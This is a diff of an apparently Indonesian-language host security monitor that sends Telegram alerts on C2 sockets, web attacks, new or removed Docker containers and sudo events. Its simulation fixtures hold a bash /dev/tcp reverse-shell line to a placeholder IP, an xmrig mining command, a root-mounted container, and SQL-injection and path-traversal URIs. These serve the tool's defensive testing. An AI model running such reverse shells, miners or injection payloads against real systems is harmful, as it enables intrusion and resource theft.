-    # 1. Check outbound C2 sockets -> AUTO-KILL / AUTO-PAUSE if high confidence!
+    # 1. Check outbound C2 sockets -> forensics ALREADY collected before kill!
     c2_hits = inspect_outbound_c2_sockets()
     fresh_c2 = [h for h in c2_hits if f"c2:{h['remote']}:{h['pid']}" not in alerted_net]
     if fresh_c2:
         action_status = "Alert Only"
-        first_pid = fresh_c2[0].get("pid", "-")
-        if cfg["auto_mitigate"] and first_pid.isdigit():
+        first_hit = fresh_c2[0]
+        first_pid = str(first_hit.get("pid", "-"))
+        should_kill = bool(first_hit.get("auto_kill", True))
+        if should_kill and cfg["auto_mitigate"] and first_pid.isdigit():
             if not dry_run:
-                _, action_status, _ = try_kill_process(first_pid)
+                _, action_status, killed_c = try_kill_process(first_pid)
+                if killed_c and not first_hit.get("container_name"):
+                    first_hit["container_name"] = killed_c
             else:
                 action_status = "Akan AUTO-KILL (dry-run)"
         msg = format_network_c2_alert(cfg["hostname"], fresh_c2, [], action_status=action_status)
-        monitor.send_telegram(cfg["bot_token"], cfg["chat_id"], msg, dry_run=dry_run)
+        dispatch_alert(cfg, state, msg, dry_run=dry_run)
         alerts.append(msg)
         for h in fresh_c2:
             alerted_net[f"c2:{h['remote']}:{h['pid']}"] = now_ts
@@ -1071,8 +1560,9 @@ def check_network_c2(cfg: dict[str, Any], state: dict[str, Any], dry_run: bool) 
     else:
         new_ports = [p for p in curr_ports if p not in known_ports and f"port:{p}" not in alerted_net]
         if new_ports:
-            msg = format_network_c2_alert(cfg["hostname"], [], new_ports)
-            monitor.send_telegram(cfg["bot_token"], cfg["chat_id"], msg, dry_run=dry_run)
+            owners = get_listening_port_owners(new_ports)
+            msg = format_network_c2_alert(cfg["hostname"], [], new_ports, port_owners=owners)
+            dispatch_alert(cfg, state, msg, dry_run=dry_run)
             alerts.append(msg)
             for p in new_ports:
                 alerted_net[f"port:{p}"] = now_ts
@@ -1090,24 +1580,35 @@ def check_network_c2(cfg: dict[str, Any], state: dict[str, Any], dry_run: bool) 
 
 
 def analyze_web_log_lines(lines: list[str]) -> dict[str, dict[str, Any]]:
-    """Parse access log lines and group detected web attacks by source IP."""
+    """Parse access log lines and group detected web attacks by source IP with method, status & UA."""
     by_ip: dict[str, dict[str, Any]] = {}
     for line in lines:
         m = NGINX_LOG_RE.match(line.strip())
         if not m:
             continue
         ip = m.group("ip")
+        method = m.group("method")
         uri = m.group("uri")
+        status = m.group("status")
+        ua = (m.groupdict().get("ua") or "").strip()
         norm_uri = deobfuscate_command(uri)
         matched_cats = [cat for cat, pat in WEB_ATTACK_PATTERNS if pat.search(norm_uri)]
         if not matched_cats:
             continue
-        entry = by_ip.setdefault(ip, {"hits": 0, "categories": Counter(), "samples": []})
+        entry = by_ip.setdefault(
+            ip,
+            {"hits": 0, "categories": Counter(), "samples": [], "methods": Counter(), "statuses": Counter(), "ua": ""},
+        )
         entry["hits"] += 1
+        entry["methods"][method] += 1
+        entry["statuses"][status] += 1
+        if ua and not entry["ua"]:
+            entry["ua"] = ua
         for cat in matched_cats:
             entry["categories"][cat] += 1
-        if len(entry["samples"]) < 3 and uri not in entry["samples"]:
-            entry["samples"].append(uri)
+        sample_entry = f"{method} {uri} [{status}]"
+        if len(entry["samples"]) < 3 and sample_entry not in entry["samples"]:
+            entry["samples"].append(sample_entry)
     return by_ip
 
 
@@ -1118,22 +1619,27 @@ def format_web_attack_alert(
     hits: int,
     categories: dict[str, int],
     samples: list[str],
+    service_ip: str = "",
+    user_agent: str = "",
     simulated: bool = False,
 ) -> str:
     top_cats = ", ".join(f"{k} ({v}x)" for k, v in sorted(categories.items(), key=lambda x: -x[1])[:3])
+    svc_lbl = f"{service} ({service_ip})" if service_ip and service_ip != "-" else service
     box = [
         f"IP Penyerang: {ip}",
-        f"Layanan     : {service}",
+        f"Target      : {monitor.trunc(svc_lbl, 25)}",
         f"Total Hit   : {hits}x (5 menit terakhir)",
-        f"Jenis       : {monitor.trunc(top_cats, 22)}",
+        f"Jenis       : {monitor.trunc(top_cats, 25)}",
     ]
     lines = soc_header("🔥", "HIGH · WEB ATTACK", "ALERT SERANGAN WEB (SQLi / RCE)", hostname, simulated=simulated)
     lines.append("<pre>" + html.escape("\n".join(box)) + "</pre>")
+    if user_agent:
+        lines.append(f"🧭 <b>User-Agent:</b> <code>{html.escape(monitor.trunc(user_agent, 90))}</code>")
     if samples:
         lines.append("")
         lines.append("🎯 <b>Contoh Payload / URI Target</b>")
         for s in samples[:3]:
-            lines.append(f"• <code>{html.escape(monitor.trunc(s, 72))}</code>")
+            lines.append(f"• <code>{html.escape(monitor.trunc(s, 86))}</code>")
     lines.extend(
         [
             "",
@@ -1155,6 +1661,9 @@ def check_web_attacks(cfg: dict[str, Any], state: dict[str, Any], dry_run: bool)
         if not out:
             continue
         findings = analyze_web_log_lines(out.splitlines())
+        if not findings:
+            continue
+        c_ip = get_container_details(cname).get("ip", "")
         for ip, info in findings.items():
             # Alert on >= 2 attack hits or any RCE/SQLi hit immediately
             has_critical = any(
@@ -1166,9 +1675,16 @@ def check_web_attacks(cfg: dict[str, Any], state: dict[str, Any], dry_run: bool)
             if key in alerted_web:
                 continue
             msg = format_web_attack_alert(
-                cfg["hostname"], cname, ip, info["hits"], dict(info["categories"]), info["samples"]
+                cfg["hostname"],
+                cname,
+                ip,
+                info["hits"],
+                dict(info["categories"]),
+                info["samples"],
+                service_ip=c_ip,
+                user_agent=info.get("ua", ""),
             )
-            monitor.send_telegram(cfg["bot_token"], cfg["chat_id"], msg, dry_run=dry_run)
+            dispatch_alert(cfg, state, msg, dry_run=dry_run)
             alerts.append(msg)
             alerted_web[key] = now_ts
 
@@ -1220,14 +1736,19 @@ def format_rogue_docker_alert(
     new_containers: list[tuple[str, str]],
     paused_list: list[str] | None = None,
     risk_notes: list[str] | None = None,
+    details_map: dict[str, dict[str, Any]] | None = None,
     simulated: bool = False,
 ) -> str:
     paused_list = paused_list or []
     risk_notes = risk_notes or []
-    tbl = [f"{'CONTAINER':<15} IMAGE"]
+    details_map = details_map or {}
+    tbl = [f"{'CONTAINER':<15} {'IP DOCKER':<13} IMAGE"]
     for name, img in new_containers[:5]:
-        tbl.append(f"{monitor.trunc(name, 15):<15} {monitor.trunc(img, 18)}")
+        d = details_map.get(name, {})
+        cip = d.get("ip") or "-"
+        tbl.append(f"{monitor.trunc(name, 15):<15} {monitor.trunc(cip, 13):<13} {monitor.trunc(img, 18)}")
     first_c = new_containers[0][0] if new_containers else "container"
+    d0 = details_map.get(first_c, {})
     badge = "CRITICAL · AUTO-PAUSED" if paused_list else "MEDIUM · DOCKER WATCH"
     icon = "🛡️" if paused_list else "🐳"
     lines = soc_header(icon, badge, "ALERT CONTAINER DOCKER BARU", hostname, simulated=simulated)
@@ -1237,6 +1758,15 @@ def format_rogue_docker_alert(
             "<pre>" + html.escape("\n".join(tbl)) + "</pre>",
         ]
     )
+    if d0:
+        mode_lbl = "Sementara (--rm, auto-hapus)" if d0.get("auto_remove") else "Permanen"
+        lines.append(
+            f"📌 <b>Detail ({html.escape(first_c)}):</b> Net <code>{html.escape(str(d0.get('network', '-')))}</code> · Mode <b>{mode_lbl}</b>"
+        )
+        if d0.get("cmd") and d0["cmd"] != "-":
+            lines.append(f"💻 <b>Command:</b>\n<code>{html.escape(monitor.trunc(str(d0['cmd']), 200))}</code>")
+        if d0.get("mounts"):
+            lines.append(f"📁 <b>Mounts:</b> <code>{html.escape(monitor.trunc(', '.join(d0['mounts'][:2]), 140))}</code>")
     if paused_list:
         lines.extend(
             [
@@ -1258,7 +1788,7 @@ def format_rogue_docker_alert(
         lines.extend(
             [
                 "",
-                "ℹ️ Abaikan jika Anda sendiri yang baru deploy. Jika bukan Anda, segera hentikan!",
+                "ℹ️ Anda juga akan otomatis dikabari lagi saat container ini berhenti/terhapus.",
                 "",
                 "⚡ <b>Hentikan &amp; Inspeksi</b>",
                 f"<pre>docker stop {html.escape(first_c)}\ndocker inspect {html.escape(first_c)} | head -n 40</pre>",
@@ -1267,34 +1797,149 @@ def format_rogue_docker_alert(
     return "\n".join(lines)
 
 
+def format_docker_removed_alert(
+    hostname: str,
+    removed_items: list[dict[str, Any]],
+    all_were_ephemeral_or_alerted: bool = False,
+    simulated: bool = False,
+) -> str:
+    if all_were_ephemeral_or_alerted:
+        icon = "✅"
+        badge = "RESOLVED · CONTAINER TERHAPUS"
+        title = "CONTAINER BARU TELAH BERHENTI / TERHAPUS"
+    else:
+        icon = "⚠️"
+        badge = "INFO · CONTAINER BERHENTI"
+        title = "CONTAINER DOCKER BERHENTI / DIHAPUS"
+
+    lines = soc_header(icon, badge, title, hostname, simulated=simulated)
+    tbl = [f"{'CONTAINER':<16} {'IP LAMA':<13} DURASI"]
+    for it in removed_items[:5]:
+        tbl.append(
+            f"{monitor.trunc(str(it.get('name', '-')), 16):<16} "
+            f"{monitor.trunc(str(it.get('ip', '-')), 13):<13} "
+            f"{monitor.trunc(str(it.get('duration', '-')), 12)}"
+        )
+    lines.append("<pre>" + html.escape("\n".join(tbl)) + "</pre>")
+
+    it0 = removed_items[0]
+    full_names = ", ".join(str(it.get("name", "-")) for it in removed_items[:5])
+    lines.append(f"🐳 <b>Container:</b> <code>{html.escape(full_names)}</code>")
+    lines.append(f"📦 <b>Image:</b> <code>{html.escape(monitor.trunc(str(it0.get('image', '-')), 70))}</code>")
+    if it0.get("cmd") and it0["cmd"] != "-":
+        lines.append(f"💻 <b>Command Terakhir:</b>\n<code>{html.escape(monitor.trunc(str(it0['cmd']), 180))}</code>")
+
+    if all_were_ephemeral_or_alerted:
+        lines.extend(
+            [
+                "",
+                "✅ <b>Konfirmasi Aman:</b> Container yang sebelumnya terdeteksi baru/sementara sudah <b>berhenti dan tidak lagi berjalan</b> di server.",
+            ]
+        )
+    else:
+        cname = str(it0.get("name", "container"))
+        lines.extend(
+            [
+                "",
+                "ℹ️ Container di atas sebelumnya termasuk layanan aktif. Jika bukan Anda yang menghentikannya, cek log terakhir:",
+                f"<pre>docker ps -a --filter name={html.escape(cname)}\ndocker logs --tail 30 {html.escape(cname)}</pre>",
+            ]
+        )
+    return "\n".join(lines)
+
+
 def check_docker_rogue(cfg: dict[str, Any], state: dict[str, Any], dry_run: bool) -> list[str]:
     curr = get_running_containers_map()
     prev: dict[str, str] = state.get("known_containers", {})
+    meta: dict[str, dict[str, Any]] = dict(state.get("container_meta", {}))
+    alerted_c: dict[str, dict[str, Any]] = dict(state.get("alerted_containers", {}))
+    now_ts = time.time()
+
     if not state.get("initialized", False) or not prev:
         if not dry_run:
             state["known_containers"] = curr
+            for name, img in curr.items():
+                meta[name] = {"image": img, "first_seen": now_ts}
+            state["container_meta"] = meta
         return []
 
+    alerts: list[str] = []
     added = [(name, img) for name, img in sorted(curr.items()) if name not in prev]
+    removed = [(name, prev[name]) for name in sorted(prev) if name not in curr]
+
+    # 1. Alert on NEW containers with full Docker IP, --rm mode, command & mounts
+    if added:
+        paused_list: list[str] = []
+        risk_notes: list[str] = []
+        details_map: dict[str, dict[str, Any]] = {}
+        for name, img in added:
+            d = get_container_details(name)
+            d["image"] = img
+            details_map[name] = d
+            meta[name] = {
+                "image": img,
+                "ip": d.get("ip", "-"),
+                "cmd": d.get("cmd", "-"),
+                "network": d.get("network", "-"),
+                "auto_remove": bool(d.get("auto_remove", False)),
+                "first_seen": now_ts,
+            }
+            alerted_c[name] = dict(meta[name])
+            risks = inspect_container_risk(name, img)
+            if risks:
+                risk_notes.append(f"{name}: {', '.join(risks)}")
+                if cfg["auto_mitigate"] and not dry_run:
+                    ok_p, _ = pause_docker_container(name)
+                    if ok_p:
+                        paused_list.append(name)
+
+        msg = format_rogue_docker_alert(
+            cfg["hostname"],
+            added,
+            paused_list=paused_list,
+            risk_notes=risk_notes,
+            details_map=details_map,
+        )
+        dispatch_alert(cfg, state, msg, dry_run=dry_run)
+        alerts.append(msg)
+
+    # 2. Alert when containers STOP / ARE REMOVED so Salman immediately knows it's gone!
+    if removed:
+        removed_items: list[dict[str, Any]] = []
+        all_alerted_or_ephemeral = True
+        for name, old_img in removed:
+            m = alerted_c.pop(name, None)
+            was_alerted = m is not None
+            saved = m or meta.pop(name, {}) or {}
+            meta.pop(name, None)
+            is_ephemeral = bool(saved.get("auto_remove", False))
+            if not (was_alerted or is_ephemeral):
+                all_alerted_or_ephemeral = False
+            first_seen = float(saved.get("first_seen", 0.0))
+            dur = format_duration_short(now_ts - first_seen) if first_seen > 0 else "tercatat"
+            removed_items.append(
+                {
+                    "name": name,
+                    "image": saved.get("image") or old_img,
+                    "ip": saved.get("ip") or "-",
+                    "cmd": saved.get("cmd") or "-",
+                    "duration": dur,
+                    "was_alerted": was_alerted,
+                }
+            )
+        msg_rm = format_docker_removed_alert(
+            cfg["hostname"],
+            removed_items,
+            all_were_ephemeral_or_alerted=all_alerted_or_ephemeral,
+        )
+        dispatch_alert(cfg, state, msg_rm, dry_run=dry_run)
+        alerts.append(msg_rm)
+
     if not dry_run:
         state["known_containers"] = curr
-    if not added:
-        return []
-
-    paused_list: list[str] = []
-    risk_notes: list[str] = []
-    for name, img in added:
-        risks = inspect_container_risk(name, img)
-        if risks:
-            risk_notes.append(f"{name}: {', '.join(risks)}")
-            if cfg["auto_mitigate"] and not dry_run:
-                ok_p, _ = pause_docker_container(name)
-                if ok_p:
-                    paused_list.append(name)
-
-    msg = format_rogue_docker_alert(cfg["hostname"], added, paused_list=paused_list, risk_notes=risk_notes)
-    monitor.send_telegram(cfg["bot_token"], cfg["chat_id"], msg, dry_run=dry_run)
-    return [msg]
+        state["container_meta"] = {k: v for k, v in meta.items() if k in curr}
+        state["alerted_containers"] = {k: v for k, v in alerted_c.items() if k in curr}
+    return alerts
 
 
 # ==============================================================================
@@ -1309,12 +1954,16 @@ def analyze_privesc_lines(lines: list[str]) -> list[dict[str, str]]:
             m = pat.search(line)
             if m:
                 gd = m.groupdict()
+                m_tty = re.search(r"TTY=([^\s;]+)", line)
+                m_rhost = re.search(r"(?:RHOST|from)=?([0-9a-fA-F:.]+)", line)
                 events.append(
                     {
                         "type": ev_type,
                         "user": gd.get("user", "-"),
-                        "cmd": (gd.get("cmd") or "-").strip(),
-                        "raw": line.strip()[:180],
+                        "tty": m_tty.group(1) if m_tty else "-",
+                        "source_ip": m_rhost.group(1) if m_rhost else "-",
+                        "cmd": redact_sensitive_cmdline((gd.get("cmd") or "-").strip()),
+                        "raw": redact_sensitive_cmdline(line.strip()[:180]),
                     }
                 )
                 break
@@ -1324,8 +1973,9 @@ def analyze_privesc_lines(lines: list[str]) -> list[dict[str, str]]:
 def format_privesc_alert(hostname: str, events: list[dict[str, str]], simulated: bool = False) -> str:
     ev = events[0]
     box = [
-        f"Jenis   : {monitor.trunc(ev['type'], 24)}",
+        f"Jenis   : {monitor.trunc(ev['type'], 25)}",
         f"User    : {ev['user']}",
+        f"TTY/IP  : {ev.get('tty', '-')} / {ev.get('source_ip', '-')}",
         f"Kejadian: {len(events)}x terdeteksi",
     ]
     lines = soc_header("🔐", "CRITICAL · PRIV-ESC", "ALERT SUDO / PRIVILEGE ESCALATION", hostname, simulated=simulated)
@@ -1333,7 +1983,7 @@ def format_privesc_alert(hostname: str, events: list[dict[str, str]], simulated:
         [
             "<pre>" + html.escape("\n".join(box)) + "</pre>",
             "",
-            f"💻 <b>Detail:</b>\n<code>{html.escape(monitor.trunc(ev['cmd'] if ev['cmd'] != '-' else ev['raw'], 180))}</code>",
+            f"💻 <b>Command / Detail:</b>\n<code>{html.escape(monitor.trunc(ev['cmd'] if ev['cmd'] != '-' else ev['raw'], 220))}</code>",
             "",
             "⚡ <b>Cek Aktivitas User</b>",
             "<pre>who\nlast -n 10\ngrep -i sudo /var/log/auth.log | tail -n 10</pre>",
@@ -1383,7 +2033,7 @@ def check_privesc(cfg: dict[str, Any], state: dict[str, Any], dry_run: bool) -> 
         return []
 
     msg = format_privesc_alert(cfg["hostname"], events)
-    monitor.send_telegram(cfg["bot_token"], cfg["chat_id"], msg, dry_run=dry_run)
+    dispatch_alert(cfg, state, msg, dry_run=dry_run)
     return [msg]
 
 
@@ -1471,7 +2121,7 @@ def check_persistence(cfg: dict[str, Any], state: dict[str, Any], dry_run: bool)
         return []
 
     msg = format_fim_alert(cfg["hostname"], changes)
-    monitor.send_telegram(cfg["bot_token"], cfg["chat_id"], msg, dry_run=dry_run)
+    dispatch_alert(cfg, state, msg, dry_run=dry_run)
     return [msg]
 
 
@@ -1535,14 +2185,24 @@ def build_simulation(scenario: str, cfg: dict[str, Any]) -> str:
             c2_sockets=[
                 {
                     "reason": "Proses shell (bash) membuka koneksi outbound ke port C2 (4444)",
-                    "local": "192.0.2.10:51822",
+                    "local": "172.17.0.5:51822",
                     "remote": "203.0.113.77:4444",
                     "remote_ip": "203.0.113.77",
+                    "dest_hint": "c2.example.invalid",
                     "comm": "bash",
                     "pid": "99412",
+                    "user": "www-data",
+                    "ppid": "88120",
+                    "parent_comm": "php-fpm",
+                    "cmdline": "bash -i >& /dev/tcp/203.0.113.77/4444 0>&1",
+                    "exe": "/usr/bin/bash",
+                    "cwd": "/var/www/html",
+                    "container_name": "php_8_3",
+                    "container_ip": "172.17.0.5",
                 }
             ],
             new_ports=[],
+            action_status="AUTO-KILLED (SIGKILL) ✅",
             simulated=True,
         )
 
@@ -1554,10 +2214,12 @@ def build_simulation(scenario: str, cfg: dict[str, Any]) -> str:
             hits=14,
             categories={"SQL Injection": 8, "RCE / React2Shell / Node2Shell": 4, "Path Traversal / LFI": 2},
             samples=[
-                "/login.php?id=1' UNION SELECT user,pass FROM information_schema.tables--",
-                "/api/action?cmd=child_process&x=__proto__",
-                "/../../etc/passwd",
+                "GET /login.php?id=1' UNION SELECT user,pass FROM information_schema.tables-- [403]",
+                "POST /api/action?cmd=child_process&x=__proto__ [403]",
+                "GET /../../etc/passwd [404]",
             ],
+            service_ip="10.0.18.3",
+            user_agent="Mozilla/5.0 sqlmap/1.8",
             simulated=True,
         )
 
@@ -1565,6 +2227,32 @@ def build_simulation(scenario: str, cfg: dict[str, Any]) -> str:
         return format_rogue_docker_alert(
             hostname=hostname,
             new_containers=[("sys-update-worker", "unknownrepo/xmrig-alpine:latest")],
+            details_map={
+                "sys-update-worker": {
+                    "ip": "172.17.0.9",
+                    "network": "bridge",
+                    "cmd": "xmrig -o stratum+tcp://pool.example.invalid:3333",
+                    "mounts": ["/:/host"],
+                    "auto_remove": False,
+                }
+            },
+            simulated=True,
+        )
+
+    if scenario == "docker_removed":
+        return format_docker_removed_alert(
+            hostname=hostname,
+            removed_items=[
+                {
+                    "name": "romantic_northcutt",
+                    "image": "php:8.3-fpm",
+                    "ip": "172.17.0.2",
+                    "cmd": "php artisan test",
+                    "duration": "1 mnt 1 dtk",
+                    "was_alerted": True,
+                }
+            ],
+            all_were_ephemeral_or_alerted=True,
             simulated=True,
         )
 
@@ -1600,7 +2288,18 @@ def main() -> int:
     parser.add_argument("--mode", choices=["all", "fast", "files"], default="all")
     parser.add_argument(
         "--simulate",
-        choices=["revshell", "dropper", "webshell", "c2_net", "web_attack", "docker_rogue", "privesc", "fim", "all"],
+        choices=[
+            "revshell",
+            "dropper",
+            "webshell",
+            "c2_net",
+            "web_attack",
+            "docker_rogue",
+            "docker_removed",
+            "privesc",
+            "fim",
+            "all",
+        ],
     )
     parser.add_argument("--send", action="store_true")
     args = parser.parse_args()
@@ -1610,7 +2309,17 @@ def main() -> int:
 
     if args.simulate:
         scenarios = (
-            ["revshell", "dropper", "webshell", "c2_net", "web_attack", "docker_rogue", "privesc", "fim"]
+            [
+                "revshell",
+                "dropper",
+                "webshell",
+                "c2_net",
+                "web_attack",
+                "docker_rogue",
+                "docker_removed",
+                "privesc",
+                "fim",
+            ]
             if args.simulate == "all"
             else [args.simulate]
         )
@@ -1628,6 +2337,10 @@ def main() -> int:
     if args.init_baseline:
         state["fim_hashes"] = snapshot_persistence_hashes()
         state["known_containers"] = get_running_containers_map()
+        state["container_meta"] = {
+            name: {"image": img, "first_seen": time.time()} for name, img in state["known_containers"].items()
+        }
+        state["alerted_containers"] = {}
         state["known_listen_ports"] = get_listening_tcp_ports()
         if cfg["auth_log_path"].is_file():
             st = cfg["auth_log_path"].stat()
@@ -1649,6 +2362,9 @@ def main() -> int:
             f"{len(state['known_containers'])} containers, {len(state['known_listen_ports'])} ports."
         )
         return 0
+
+    # Retry any previously failed Telegram alerts first so zero alerts are ever lost
+    flush_pending_alerts(cfg, state, dry_run=args.dry_run)
 
     if args.mode in ("all", "fast"):
         check_processes(cfg, state, dry_run=args.dry_run)
